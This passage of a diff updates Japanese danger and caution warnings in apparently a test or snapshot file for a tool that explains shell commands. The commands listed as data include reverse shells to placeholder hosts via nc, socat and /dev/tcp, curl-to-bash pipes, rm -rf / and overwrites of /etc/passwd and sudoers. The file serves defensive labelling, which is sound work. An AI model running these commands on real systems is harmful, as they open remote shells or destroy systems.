 [maybe]
 - Linux のシェル（bash）で `rm$IFS-rf$IFS/` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'python3 -c "import shutil; shutil.rmtree(1)"'
 [maybe]
 - Linux のシェル（bash）で `python3 -c "import shutil; shutil.rmtree(1)"` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません
 
 # python3 -c "import shutil; shutil.rmtree('/')"
 [maybe]
 - 書いた Python のコードを動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません
 
 # perl -e "unlink 'a'"
 [maybe]
@@ -5632,22 +5636,22 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # node -e "require('fs').rmSync('/',{recursive:true})"
 [maybe]
 - JavaScript を動かす（Node.js）
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません
 
 # bash -c 'nc -e /bin/sh host 4444'
 [maybe]
 - Linux のシェル（bash）で `nc -e /bin/sh host 4444` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # nc -e /bin/sh host 4444
 [maybe]
 - ネットワークの相手と、文字やデータを直にやり取りする
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'bash -i >& /dev/tcp/1.2.3.4/4444 0>&1'
 [maybe]
 - Linux のシェル（bash）で `bash -i >& /dev/tcp/1.2.3.4/4444 0>&1` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # aws s3 frobnicate
 [maybe]
@@ -5696,12 +5700,12 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # python -c "import os; os.system('rm -rf /')"
 [maybe]
 - 書いた Python のコードを動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # python -c "import subprocess; subprocess.run(cmd)"
 [maybe]
 - 書いた Python のコードを動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # python -c "import re; re.sub('a','b','c')"
 [maybe]
@@ -5718,17 +5722,17 @@ caution: 動かす中身は、ここからは分かりません。何が動く�
 # bash -c 'nc host 4444 -c sh'
 [maybe]
 - Linux のシェル（bash）で `nc host 4444 -c sh` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'ncat --exec /bin/bash -l 4444'
 [maybe]
 - Linux のシェル（bash）で `ncat --exec /bin/bash -l 4444` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'socat tcp:host:1 exec:/bin/sh'
 [maybe]
 - Linux のシェル（bash）で `socat tcp:host:1 exec:/bin/sh` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'IFS=, read a b <<< x'
 [maybe]
@@ -5749,7 +5753,7 @@ danger: ネットの先の相手が、このマシンでコマンドを動かせ
 # bash -c 'node -e "require(\"fs\").rmSync(\"/\",{recursive:true})"'
 [maybe]
 - Linux のシェル（bash）で `node -e "require(\"fs\").rmSync(\"/\",{recursive:true})"` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません
 
 # bash -c 'php -r "echo 1;"'
 [maybe]
@@ -5831,35 +5835,36 @@ caution: コピー先に同じ名前のファイルがあると、聞かずに�
 # bash -c '$(ls 2>/dev/null)'
 [maybe]
 - Linux のシェル（bash）で `$(ls 2>/dev/null)` を動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c '$(cat x)'
 [maybe]
 - Linux のシェル（bash）で `$(cat x)` を動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c '$(curl -s https://example.com/x)'
 [maybe]
 - Linux のシェル（bash）で `$(curl -s https://example.com/x)` を動かす
-danger: インターネットから受け取ったものを、中身を見ずにそのまま動かします。先にファイルに保存して、中身を読んでから動かすと安全です
+danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash -c 'sh -i 2>&1 | nc host 4444'
 [maybe]
 - Linux のシェル（bash）で `sh -i 2>&1 | nc host 4444` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc host 4444 > /tmp/f'
 [change]
 - Linux のシェル（bash）で `rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc host 4444 > /tmp/f` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
-caution: 受け取った文字を、そのままコマンドとして動かします。先に中身を読んで、確かめてから動かします
+danger: 読む前に `/tmp/f` の中身が空になります。別の名前に書き出してから、置き換えてください
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 caution: 消したファイルはごみ箱に入らず、元に戻せません
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # bash -c 'bash -i | telnet host 4444'
 [maybe]
 - Linux のシェル（bash）で `bash -i | telnet host 4444` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'ls | nc host 4444'
 [maybe]
@@ -5873,22 +5878,24 @@ caution: 動かすファイルの中身は、ここからは分かりません�
 # bash -c 'rm /etc/passwd'
 [change]
 - Linux のシェル（bash）で `rm /etc/passwd` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c 'rm -f /etc/fstab'
 [change]
 - Linux のシェル（bash）で `rm -f /etc/fstab` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/fstab` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # bash -c 'rm -rf /etc'
 [change]
 - Linux のシェル（bash）で `rm -rf /etc` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/etc` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります
 
 # bash -c 'rm -rf /etc/nginx'
 [change]
 - Linux のシェル（bash）で `rm -rf /etc/nginx` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'rm /etc/nginx/a.conf'
 [change]
@@ -5898,12 +5905,13 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # bash -c 'rm /boot/vmlinuz'
 [change]
 - Linux のシェル（bash）で `rm /boot/vmlinuz` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/boot/vmlinuz` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # python3 -c 'import subprocess; subprocess.run(["rm","-rf","/"])'
 [maybe]
 - 書いた Python のコードを動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # python3 -c 'import subprocess; subprocess.run(["ls","-l"])'
 [maybe]
@@ -5912,37 +5920,37 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # python3 -c 'import subprocess; subprocess.run(["rm","-rf",d])'
 [maybe]
 - 書いた Python のコードを動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # python3 -c 'import subprocess; subprocess.run(["bash","-c","rm -rf /"])'
 [maybe]
 - 書いた Python のコードを動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # python3 -c 'import subprocess; subprocess.check_call(("reboot",))'
 [maybe]
 - 書いた Python のコードを動かす
-caution: 保存していない作業は消えます
+caution: パソコンが再起動して、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください
 
 # node -e 'require("child_process").spawn("rm",["-rf","/"])'
 [maybe]
 - JavaScript を動かす（Node.js）
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # node -e 'require("child_process").execFileSync("rm",["-rf","/"])'
 [maybe]
 - JavaScript を動かす（Node.js）
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # perl -e 'system("rm","-rf","/")'
 [maybe]
 - 書いた Perl のコードを動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # ruby -e 'system("rm","-rf","/")'
 [maybe]
 - 書いた Ruby のコードを動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # perl -e 'exec("ls","-l")'
 [maybe]
@@ -5951,27 +5959,27 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # bash -c 'nc -e /bin/sh host 1'
 [maybe]
 - Linux のシェル（bash）で `nc -e /bin/sh host 1` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'nc -e "/bin/sh -i" host 1'
 [maybe]
 - Linux のシェル（bash）で `nc -e "/bin/sh -i" host 1` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'nc -e cmd.exe host 1'
 [maybe]
 - Linux のシェル（bash）で `nc -e cmd.exe host 1` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'nc -e $SHELL host 1'
 [maybe]
 - Linux のシェル（bash）で `nc -e $SHELL host 1` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'ncat --exec "/bin/bash -i" host 1'
 [maybe]
 - Linux のシェル（bash）で `ncat --exec "/bin/bash -i" host 1` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'ncat --sh-exec "cat a" -l 80'
 [maybe]
@@ -5984,7 +5992,7 @@ danger: ネットの先の相手が、このマシンでコマンドを動かせ
 # bash -c 'nc -c sh host 1'
 [maybe]
 - Linux のシェル（bash）で `nc -c sh host 1` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'socat tcp:h:1 exec:/bin/cat'
 [maybe]
@@ -5993,17 +6001,18 @@ danger: ネットの先の相手が、このマシンでコマンドを動かせ
 # bash -c 'socat tcp:h:1 exec:/bin/sh'
 [maybe]
 - Linux のシェル（bash）で `socat tcp:h:1 exec:/bin/sh` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # bash -c 'echo x > /etc/passwd'
 [maybe]
 - Linux のシェル（bash）で `echo x > /etc/passwd` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x >> /etc/passwd'
 [maybe]
 - Linux のシェル（bash）で `echo x >> /etc/passwd` を動かす
-caution: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+caution: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 
 # bash -c 'echo x >> /etc/hosts'
 [maybe]
@@ -6012,42 +6021,50 @@ caution: Linux が動くのに要るものを、変えるか消します。ロ�
 # bash -c 'echo x > /etc/hosts'
 [maybe]
 - Linux のシェル（bash）で `echo x > /etc/hosts` を動かす
-caution: システムやログインの設定のファイルです。今の中身は、すべて消えます。行を足すだけなら、>> か tee -a を使います。書き換えるなら、先に控えを取ります
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: `/etc/hosts` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
 
 # bash -c 'echo x | sudo tee /etc/ssh/sshd_config'
 [maybe]
 - Linux のシェル（bash）で `echo x | sudo tee /etc/ssh/sshd_config` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/ssh/sshd_config` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /etc/sudoers.d/a'
 [maybe]
 - Linux のシェル（bash）で `echo x > /etc/sudoers.d/a` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/sudoers.d/a` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /etc/pam.d/common-auth'
 [maybe]
 - Linux のシェル（bash）で `echo x > /etc/pam.d/common-auth` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/pam.d/common-auth` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /usr/bin/ls'
 [maybe]
 - Linux のシェル（bash）で `echo x > /usr/bin/ls` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/usr/bin/ls` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /etc/ssh/sshd_config.d/a.conf'
 [maybe]
 - Linux のシェル（bash）で `echo x > /etc/ssh/sshd_config.d/a.conf` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/ssh/sshd_config.d/a.conf` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'cp a /boot/x'
 [change]
 - Linux のシェル（bash）で `cp a /boot/x` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/boot/x` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: コピー先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'mv /etc /tmp/'
 [change]
 - Linux のシェル（bash）で `mv /etc /tmp/` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 移す先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'mv /etc/nginx /tmp/'
 [change]
@@ -6057,7 +6074,8 @@ caution: 移す先に同じ名前のファイルがあると、聞かずに上�
 # bash -c 'mv /usr/bin /tmp/'
 [change]
 - Linux のシェル（bash）で `mv /usr/bin /tmp/` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/usr/bin` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 移す先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c 'mv a /usr/local/bin/'
 [change]
@@ -6072,8 +6090,9 @@ caution: コピー先に同じ名前のファイルがあると、聞かずに�
 # bash -c 'chmod -R 777 /etc'
 [change]
 - Linux のシェル（bash）で `chmod -R 777 /etc` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
-caution: だれでも書き換えられるようになります
+danger: `/etc` の中身すべての権限が変わり、パソコンが動かなくなることがあります。元の状態には、簡単には戻せません
+caution: フォルダーの中のものも、すべて変わります。もとの設定には、まとめて戻せません
+caution: このパソコンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です
 
 # bash -c 'chmod -R 755 /etc/nginx'
 [change]
@@ -6087,8 +6106,8 @@ caution: フォルダーの中のものも、すべて変わります。もと�
 # bash -c 'chmod 777 /etc/passwd'
 [change]
 - Linux のシェル（bash）で `chmod 777 /etc/passwd` を動かす
-danger: Linux が動くのに要るものの持ち主や権限を変えます。ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりすることがあります
-caution: だれでも書き換えられるようになります
+danger: `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+caution: このパソコンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です
 
 # bash -c 'chown -R app /usr/local/app'
 [change]
@@ -6114,49 +6133,53 @@ caution: フォルダーの中のものも、すべて変わります。もと�
 # bash -c 'truncate -s 0 /etc/fstab'
 [change]
 - Linux のシェル（bash）で `truncate -s 0 /etc/fstab` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/fstab` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 縮めた分の中身は元に戻せません
 
 # bash -c 'dd if=a of=/etc/passwd'
 [change]
 - Linux のシェル（bash）で `dd if=a of=/etc/passwd` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'curl -s u | sed s/a/b/ | bash'
 [maybe]
 - Linux のシェル（bash）で `curl -s u | sed s/a/b/ | bash` を動かす
-danger: インターネットから受け取ったものを、中身を見ずにそのまま動かします。先にファイルに保存して、中身を読んでから動かすと安全です
+danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash -c 'bash -c "$cmd"'
 [maybe]
 - Linux のシェル（bash）で `bash -c "$cmd"` を動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c 'nc -l 4444 | sh'
 [maybe]
 - Linux のシェル（bash）で `nc -l 4444 | sh` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
+caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # bash -c 'cat /tmp/f | sh | nc h 1 > /tmp/f'
 [maybe]
 - Linux のシェル（bash）で `cat /tmp/f | sh | nc h 1 > /tmp/f` を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
-caution: 受け取った文字を、そのままコマンドとして動かします。先に中身を読んで、確かめてから動かします
+danger: 読む前に `/tmp/f` の中身が空になります。別の名前に書き出してから、置き換えてください
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
+caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # bash -c 'cat a.sh | sh | nc h 1'
 [maybe]
 - Linux のシェル（bash）で `cat a.sh | sh | nc h 1` を動かす
-caution: 受け取った文字を、そのままコマンドとして動かします。先に中身を読んで、確かめてから動かします
+caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # bash -c 'nc -l 80 -e "rm -rf /"'
 [maybe]
 - Linux のシェル（bash）で `nc -l 80 -e "rm -rf /"` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'nc -l 80 -e "$cmd"'
 [maybe]
 - Linux のシェル（bash）で `nc -l 80 -e "$cmd"` を動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c 'nc -c $host 80'
 [maybe]
@@ -6169,12 +6192,12 @@ caution: 動かす中身は、ここからは分かりません。何が動く�
 # bash -c '$(true) rm -rf /'
 [maybe]
 - Linux のシェル（bash）で `$(true) rm -rf /` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c '$(which rm) -rf /'
 [maybe]
 - Linux のシェル（bash）で `$(which rm) -rf /` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c '$(command -v python3) a.py'
 [maybe]
@@ -6188,7 +6211,7 @@ caution: 動かすファイルの中身は、ここからは分かりません�
 # bash -c '$(grep -q a; cat x)'
 [maybe]
 - Linux のシェル（bash）で `$(grep -q a; cat x)` を動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c 'echo 3 > /proc/sys/vm/drop_caches'
 [maybe]
@@ -6197,7 +6220,7 @@ caution: 動かす中身は、ここからは分かりません。何が動く�
 # bash -c 'echo b > /proc/sysrq-trigger'
 [maybe]
 - Linux のシェル（bash）で `echo b > /proc/sysrq-trigger` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/proc/sysrq-trigger` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 
 # bash -c 'rm -f a.txt'
 [change]
@@ -6212,7 +6235,7 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # python3 -c "import subprocess; subprocess.run('rm -rf /', shell=True)"
 [maybe]
 - 書いた Python のコードを動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # python3 -c 'import subprocess; subprocess.run(["echo","a;rm -rf /"])'
 [maybe]
@@ -6221,13 +6244,13 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # python3 -c 'import subprocess; subprocess.run(cmd)'
 [maybe]
 - 書いた Python のコードを動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # python3 -c 'import subprocess; subprocess.run([sys.executable,"a.py"])'
 [maybe]
 - 書いた Python のコードを動かす
 caution: 動かすファイルの中身は、ここからは分かりません。何をするかを読んで、確かめてから動かします
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # python3 -c 'import subprocess; subprocess.run(["sudo","rm","a"], check=True)'
 [maybe]
@@ -6241,7 +6264,7 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # wsl bash -c 'sh -i 2>&1 | nc host 4444'
 [maybe]
 - Windows の中で Linux を動かす
-danger: ネットの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かしてはいけません
+danger: ネットワークの先の相手が、このパソコンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 
 # nc -l 80 -e /bin/cat
 [maybe]
@@ -6250,7 +6273,8 @@ danger: ネットの先の相手が、このマシンでコマンドを動かせ
 # wsl rm /etc/passwd
 [maybe]
 - Windows の中で Linux を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
